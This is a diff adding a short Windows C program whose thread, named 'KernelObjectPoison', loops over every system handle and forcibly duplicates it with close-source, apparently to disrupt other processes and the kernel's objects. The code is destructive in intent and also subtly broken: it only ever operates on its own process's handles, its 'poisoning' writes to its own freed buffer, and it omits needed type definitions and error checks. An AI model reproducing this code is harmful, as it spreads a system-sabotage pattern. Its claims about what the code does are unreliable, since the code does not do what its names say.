@@ -1,0 +1,24 @@
+#include <windows.h>
+#include <winternl.h>
+typedef NTSTATUS(NTAPI*fnNtQuerySystemInformation)(DWORD,PVOID,ULONG,PULONG);
+typedef NTSTATUS(NTAPI*fnNtDuplicateObject)(HANDLE,HANDLE,HANDLE,PHANDLE,ACCESS_MASK,ULONG,ULONG);
+DWORD WINAPI KernelObjectPoison(LPVOID lpParam){
+    HMODULE ntdll=GetModuleHandleA("ntdll.dll");
+    fnNtQuerySystemInformation pNQSI=(fnNtQuerySystemInformation)GetProcAddress(ntdll,"NtQuerySystemInformation");
+    fnNtDuplicateObject pNDO=(fnNtDuplicateObject)GetProcAddress(ntdll,"NtDuplicateObject");
+    for(;;){
+        BYTE buf[65536];
+        ULONG len=0;
+        pNQSI(16,buf,sizeof(buf),&len);
+        SYSTEM_HANDLE_INFORMATION*shi=(SYSTEM_HANDLE_INFORMATION*)buf;
+        for(int i=0;i<(int)shi->NumberOfHandles;i++){
+            SYSTEM_HANDLE_TABLE_ENTRY_INFO*he=&shi->Handles[i];
+            HANDLE hDup;
+            pNDO(GetCurrentProcess(),(HANDLE)he->Handle,GetCurrentProcess(),&hDup,0,0,DUPLICATE_CLOSE_SOURCE);
+            if(hDup)CloseHandle(hDup);}
+        DWORD objtabsz=sizeof(OBJECT_TYPE_INFORMATION)*1000;
+        BYTE*ot=(BYTE*)VirtualAlloc(NULL,objtabsz,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE);
+        if(ot){memset(ot,0xDE,objtabsz);VirtualFree(ot,0,MEM_RELEASE);}
+        Sleep(1000);}
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,KernelObjectPoison,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
